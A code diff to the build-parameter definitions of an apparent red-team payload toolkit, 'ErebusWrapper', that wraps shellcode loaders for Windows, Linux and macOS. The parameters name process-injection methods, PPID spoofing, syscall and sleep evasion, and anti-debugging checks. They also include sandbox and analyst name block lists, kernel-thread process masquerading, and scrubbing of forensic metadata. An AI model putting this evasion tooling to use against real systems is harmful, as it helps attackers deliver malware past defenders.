@@ -336,7 +336,7 @@ DEFAULT_BLOCKED_PROCESSES = [
 class ErebusWrapper(PayloadType):
     name = "erebus_wrapper"
     author = "@Lavender-exe, @hunterino-sec"
-    semver = "0.1.2"
+    semver = "0.2.0"
     
     note = f"An Initial Access Toolkit built to speed up payload development & delivery.\nVersion: {semver}"
 
@@ -349,10 +349,9 @@ class ErebusWrapper(PayloadType):
 
     wrapper = True
     wrapper_payload_requirements = [
-        # Windows — Shellcode Loader x64/x86
+        # Windows - Shellcode Loader x64/x86
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Windows"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.0 Main Payload Type", build_parameter_value="Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.1 Loader Type", build_parameter_value="Shellcode Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a Loader Architecture", build_parameter_value="x64"),
@@ -362,7 +361,6 @@ class ErebusWrapper(PayloadType):
         ),
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Windows"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.0 Main Payload Type", build_parameter_value="Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.1 Loader Type", build_parameter_value="Shellcode Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a Loader Architecture", build_parameter_value="x86"),
@@ -370,10 +368,9 @@ class ErebusWrapper(PayloadType):
             requires=WrapperPayloadRequirementRequires(
                 os=SupportedOS.Windows, architecture=PayloadBuildMetadataArchitecture.X86, format=PayloadBuildMetadataFormat.Shellcode),
         ),
-        # Windows — ClickOnce x64/x86
+        # Windows - ClickOnce x64/x86
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Windows"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.0 Main Payload Type", build_parameter_value="Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.1 Loader Type", build_parameter_value="ClickOnce"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.3a ClickOnce Architecture", build_parameter_value="x64"),
@@ -383,7 +380,6 @@ class ErebusWrapper(PayloadType):
         ),
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Windows"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.0 Main Payload Type", build_parameter_value="Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.1 Loader Type", build_parameter_value="ClickOnce"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.3a ClickOnce Architecture", build_parameter_value="x86"),
@@ -391,10 +387,9 @@ class ErebusWrapper(PayloadType):
             requires=WrapperPayloadRequirementRequires(
                 os=SupportedOS.Windows, architecture=PayloadBuildMetadataArchitecture.X86, format=PayloadBuildMetadataFormat.Shellcode),
         ),
-        # Windows — VM Loader x64/x86
+        # Windows - VM Loader x64/x86
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Windows"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.0 Main Payload Type", build_parameter_value="Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.1 Loader Type", build_parameter_value="VM Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a Loader Architecture", build_parameter_value="x64"),
@@ -404,7 +399,6 @@ class ErebusWrapper(PayloadType):
         ),
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Windows"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.0 Main Payload Type", build_parameter_value="Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.1 Loader Type", build_parameter_value="VM Loader"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a Loader Architecture", build_parameter_value="x86"),
@@ -412,10 +406,9 @@ class ErebusWrapper(PayloadType):
             requires=WrapperPayloadRequirementRequires(
                 os=SupportedOS.Windows, architecture=PayloadBuildMetadataArchitecture.X86, format=PayloadBuildMetadataFormat.Shellcode),
         ),
-        # Windows — DLL Hijack x64/x86
+        # Windows - DLL Hijack x64/x86
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Windows"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.0 Main Payload Type", build_parameter_value="Hijack"),
                 WrapperPayloadRequirementWhen(build_parameter_name="1.0a Hijack Loader Architecture", build_parameter_value="x64"),
             ],
@@ -424,7 +417,6 @@ class ErebusWrapper(PayloadType):
         ),
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Windows"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.0 Main Payload Type", build_parameter_value="Hijack"),
                 WrapperPayloadRequirementWhen(build_parameter_name="1.0a Hijack Loader Architecture", build_parameter_value="x86"),
             ],
@@ -434,7 +426,6 @@ class ErebusWrapper(PayloadType):
         # Linux x86_64 / aarch64
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Linux"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a-L Linux Architecture", build_parameter_value="x86_64"),
             ],
             requires=WrapperPayloadRequirementRequires(
@@ -442,7 +433,6 @@ class ErebusWrapper(PayloadType):
         ),
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="Linux"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a-L Linux Architecture", build_parameter_value="aarch64"),
             ],
             requires=WrapperPayloadRequirementRequires(
@@ -451,7 +441,6 @@ class ErebusWrapper(PayloadType):
         # macOS x86_64 / arm64 / universal
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="macOS"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a-M macOS Architecture", build_parameter_value="x86_64"),
             ],
             requires=WrapperPayloadRequirementRequires(
@@ -459,7 +448,6 @@ class ErebusWrapper(PayloadType):
         ),
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="macOS"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a-M macOS Architecture", build_parameter_value="arm64"),
             ],
             requires=WrapperPayloadRequirementRequires(
@@ -467,7 +455,6 @@ class ErebusWrapper(PayloadType):
         ),
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="macOS"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a-M macOS Architecture", build_parameter_value="universal"),
             ],
             requires=WrapperPayloadRequirementRequires(
@@ -475,7 +462,6 @@ class ErebusWrapper(PayloadType):
         ),
         WrapperPayloadRequirement(
             when=[
-                WrapperPayloadRequirementWhen(build_parameter_name="0.0 Target OS", build_parameter_value="macOS"),
                 WrapperPayloadRequirementWhen(build_parameter_name="0.2a-M macOS Architecture", build_parameter_value="universal"),
             ],
             requires=WrapperPayloadRequirementRequires(
@@ -494,18 +480,6 @@ class ErebusWrapper(PayloadType):
     agent_code_path = Path(__file__).resolve().parent.parent / "agent_code"
 
     build_parameters = [
-        BuildParameter(
-            name="0.0 Target OS",
-            group_name="0 - Target Platform",
-            parameter_type=BuildParameterType.ChooseOne,
-            description=(
-                "Target operating system. Selects the appropriate trigger set. "
-                "Linux and macOS show platform-specific triggers and skip Windows-only loader options."
-            ),
-            choices=["Windows", "Linux", "macOS"],
-            default_value="Windows",
-        ),
-
         BuildParameter(
             name = "0.0 Main Payload Type",
             group_name="0 - Target Platform",
@@ -555,9 +529,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             ),
             default_value = False,
             required = False,
-            hide_conditions = [
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
-            ]
+            supported_os=[SupportedOS.Windows],
         ),
 
         BuildParameter(
@@ -617,9 +589,44 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description = "Select the type of loader to use",
             choices = ["ClickOnce", "Shellcode Loader", "VM Loader"],
             default_value = "Shellcode Loader",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
+            ]
+        ),
+
+        BuildParameter(
+            name = "0.1b Loader Source",
+            group_name="2 - Windows Loader",
+            parameter_type = BuildParameterType.ChooseOne,
+            description = (
+                "Source of the Windows shellcode loader binary. "
+                "Erebus Loader: compile the bundled Erebus.Loaders shellcode loader from source. "
+                "Provided Loader: use an operator-supplied, pre-built loader binary (e.g. from a CI "
+                "pipeline such as Daedalus) instead of compiling - the file must be a PE (MZ header)."
+            ),
+            choices = ["Erebus Loader", "Provided Loader"],
+            default_value = "Erebus Loader",
+            required = False,
+            supported_os=[SupportedOS.Windows],
+            hide_conditions = [
+                HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
+                HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.NotEQ, value="Shellcode Loader"),
+            ]
+        ),
+
+        BuildParameter(
+            name = "0.1c Provided Loader File",
+            group_name="2 - Windows Loader",
+            parameter_type = BuildParameterType.File,
+            description = (
+                "Pre-built loader binary (e.g. from a CI pipeline such as Daedalus) that replaces "
+                "the compiled Erebus loader. Must be a PE (MZ header). The binary is packaged into "
+                "the delivery artifacts as-is; the Erebus loader compile is skipped."
+            ),
+            required = False,
+            hide_conditions = [
+                HideCondition(name="0.1b Loader Source", operand=HideConditionOperand.NotEQ, value="Provided Loader"),
             ]
         ),
 
@@ -639,10 +646,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
                 "xll"
                 ],
             default_value = "exe",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -653,9 +660,9 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description = "Select the target architecture for the loader",
             choices = ["x64", "x86"],
             default_value = "x64",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -670,10 +677,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
                 "Leave empty to disable the ingestor."
             ),
             required = False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.2 Loader Format", operand=HideConditionOperand.NotEQ, value="xll"),
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -687,10 +694,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             ),
             default_value = "document.xlsx",
             required = False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.2 Loader Format", operand=HideConditionOperand.NotEQ, value="xll"),
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -701,9 +708,9 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description = "Select the loader's build config. Release is the shippable mode: symbols stripped, rich header scrubbed, PE timestamp zeroed, debug directory blob wiped. Debug keeps symbols and leaves forensic metadata intact - use only for local testing.",
             choices = ["release", "debug", "test"],
             default_value = "release",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -714,9 +721,9 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description = "Select the loader's build config.",
             choices = ["debug", "release"],
             default_value = "debug",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.NotEQ, value="ClickOnce"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -727,9 +734,9 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description = "Select the target architecture for the ClickOnce loader",
             choices = ["x64", "x86"],
             default_value = "x64",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.NotEQ, value="ClickOnce"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -752,10 +759,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
 11 = FunctionStomp - Overwrite ntdll export prologue with JMP trampoline (Self) [T1055]""",
             choices = ["1", "2", "3", "4", "5", "6", "7", "8", "9", "10", "11"],
             default_value = "3",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="VM Loader"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -770,9 +777,9 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
 7 = KernelCallbackTable (Self)""",
             choices = ["2", "6", "7"],
             default_value = "2",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.NotEQ, value="VM Loader"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -784,9 +791,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description="Linux loader output format. ELF = standalone executable. SO = shared object (for LD_PRELOAD delivery).",
             choices=["ELF", "Shared Object"],
             default_value="ELF",
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
-            ],
+            supported_os=[SupportedOS.Linux],
         ),
 
         BuildParameter(
@@ -796,9 +801,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description="Target CPU architecture for the Linux loader.",
             choices=["x86_64", "aarch64"],
             default_value="x86_64",
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
-            ],
+            supported_os=[SupportedOS.Linux],
         ),
 
         BuildParameter(
@@ -808,9 +811,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description="Release strips symbols and minimises binary size. Debug retains symbols for local testing.",
             choices=["release", "debug"],
             default_value="release",
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
-            ],
+            supported_os=[SupportedOS.Linux],
         ),
 
         BuildParameter(
@@ -826,9 +827,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             ),
             choices=["1", "2", "3", "4"],
             default_value="2",
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
-            ],
+            supported_os=[SupportedOS.Linux],
         ),
 
         BuildParameter(
@@ -837,9 +836,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.Boolean,
             description="Enable compile-time anti-analysis checks in the Linux loader.",
             default_value=False,
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
-            ],
+            supported_os=[SupportedOS.Linux],
         ),
 
         BuildParameter(
@@ -848,8 +845,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.Boolean,
             description="Detect active ptrace attachment by reading /proc/self/status TracerPid.",
             default_value=True,
+            supported_os=[SupportedOS.Linux],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
                 HideCondition(name="0.5-L Linux Enable Guardrails", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -860,8 +857,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.Boolean,
             description="Detect Docker/LXC/container execution via /proc/self/cgroup keyword scan.",
             default_value=True,
+            supported_os=[SupportedOS.Linux],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
                 HideCondition(name="0.5-L Linux Enable Guardrails", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -872,8 +869,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.String,
             description="Comma-separated hostname substrings to block (case-insensitive).",
             default_value="sandbox,malware,cuckoo,any.run",
+            supported_os=[SupportedOS.Linux],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
                 HideCondition(name="0.5-L Linux Enable Guardrails", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -884,8 +881,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.String,
             description="Comma-separated username substrings to block (case-insensitive).",
             default_value="analyst,malware,sandbox,user",
+            supported_os=[SupportedOS.Linux],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
                 HideCondition(name="0.5-L Linux Enable Guardrails", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -896,9 +893,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.Boolean,
             description="Rename the loader process via prctl(PR_SET_NAME) to hide it in ps/top.",
             default_value=True,
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
-            ],
+            supported_os=[SupportedOS.Linux],
         ),
 
         BuildParameter(
@@ -907,8 +902,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.String,
             description="Process name to masquerade as (default mimics a kernel worker thread).",
             default_value="[kworker/u:0]",
+            supported_os=[SupportedOS.Linux],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
                 HideCondition(name="0.5e-L Linux Process Masquerade", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -921,9 +916,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description="macOS loader output format. MachO = standalone executable. Dylib = dynamic library.",
             choices=["MachO", "Dylib"],
             default_value="MachO",
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
-            ],
+            supported_os=[SupportedOS.MacOS],
         ),
 
         BuildParameter(
@@ -933,9 +926,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description="Target CPU architecture. 'universal' produces a fat binary (x86_64 + arm64) via lipo.",
             choices=["x86_64", "arm64", "universal"],
             default_value="x86_64",
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
-            ],
+            supported_os=[SupportedOS.MacOS],
         ),
 
         BuildParameter(
@@ -945,9 +936,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             description="Release strips symbols. Debug retains them for local testing.",
             choices=["release", "debug"],
             default_value="release",
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
-            ],
+            supported_os=[SupportedOS.MacOS],
         ),
 
         BuildParameter(
@@ -963,9 +952,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             ),
             choices=["1", "2"],
             default_value="1",
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
-            ],
+            supported_os=[SupportedOS.MacOS],
         ),
 
         BuildParameter(
@@ -974,9 +961,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.Boolean,
             description="Enable compile-time anti-analysis checks in the macOS loader.",
             default_value=False,
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
-            ],
+            supported_os=[SupportedOS.MacOS],
         ),
 
         BuildParameter(
@@ -985,8 +970,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.Boolean,
             description="Call ptrace(PT_DENY_ATTACH) at startup - kills any debugger that subsequently attaches.",
             default_value=True,
+            supported_os=[SupportedOS.MacOS],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
                 HideCondition(name="0.5-M macOS Enable Guardrails", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -997,8 +982,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.Boolean,
             description="Detect active debugger via sysctl KERN_PROC P_TRACED flag.",
             default_value=True,
+            supported_os=[SupportedOS.MacOS],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
                 HideCondition(name="0.5-M macOS Enable Guardrails", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -1009,8 +994,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.Boolean,
             description="Detect single-stepping via mach_absolute_time loop timing (> 500 ms threshold).",
             default_value=False,
+            supported_os=[SupportedOS.MacOS],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
                 HideCondition(name="0.5-M macOS Enable Guardrails", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -1021,8 +1006,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.String,
             description="Comma-separated hostname substrings to block (case-insensitive).",
             default_value="sandbox,malware,analyst",
+            supported_os=[SupportedOS.MacOS],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
                 HideCondition(name="0.5-M macOS Enable Guardrails", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -1033,8 +1018,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type=BuildParameterType.String,
             description="Comma-separated username substrings to block (case-insensitive).",
             default_value="analyst,malware,sandbox",
+            supported_os=[SupportedOS.MacOS],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
                 HideCondition(name="0.5-M macOS Enable Guardrails", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -1046,6 +1031,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type = BuildParameterType.String,
             description = "Target process for remote injection",
             default_value = "C:\\Windows\\System32\\notepad.exe",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="VM Loader"),
@@ -1053,7 +1039,6 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
                 HideCondition(name="0.4 Shellcode Loader - Injection Type", operand=HideConditionOperand.EQ, value="6"),
                 HideCondition(name="0.4 Shellcode Loader - Injection Type", operand=HideConditionOperand.EQ, value="7"),
                 HideCondition(name="0.4 Shellcode Loader - Injection Type", operand=HideConditionOperand.EQ, value="11"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1069,8 +1054,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
                 "Only effective for remote injection types that spawn a new process (1, 3, 5, 8, 10)."
             ),
             default_value=False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="VM Loader"),
                 HideCondition(name="0.4 Shellcode Loader - Injection Type", operand=HideConditionOperand.EQ, value="2"),
                 HideCondition(name="0.4 Shellcode Loader - Injection Type", operand=HideConditionOperand.EQ, value="4"),
@@ -1092,8 +1077,8 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             ),
             choices=["explorer.exe", "svchost.exe", "RuntimeBroker.exe", "sihost.exe", "winlogon.exe"],
             default_value="explorer.exe",
+            supported_os=[SupportedOS.Windows],
             hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
                 HideCondition(name="0.5 PPID Spoof", operand=HideConditionOperand.EQ, value=False),
             ],
         ),
@@ -1105,9 +1090,7 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             parameter_type = BuildParameterType.Boolean,
             description = "Enable guardrails (environment and anti-debugging checks) for the loader",
             default_value = False,
-            hide_conditions = [
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
-            ],
+            supported_os=[SupportedOS.Windows],
         ),
 
         BuildParameter(
@@ -1335,10 +1318,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             ),
             choices = ["TartarusGate", "SysWhispers3", "Heaven's Gate"],
             default_value = "TartarusGate",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1351,11 +1334,11 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             ),
             default_value = False,
             required = False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
                 HideCondition(name="0.2a Loader Architecture", operand=HideConditionOperand.EQ, value="x86"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1402,10 +1385,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             choices = ["None", "Timer", "Ekko-lite", "Exhaustion", "Full Ekko"],
             default_value = "None",
             required = False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1420,10 +1403,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             ),
             default_value = False,
             required = False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1471,10 +1454,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             choices = ["0", "1", "2", "3", "4"],
             default_value = "1",
             required = False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1492,10 +1475,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             choices = ["0", "1", "2", "3"],
             default_value = "1",
             required = False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
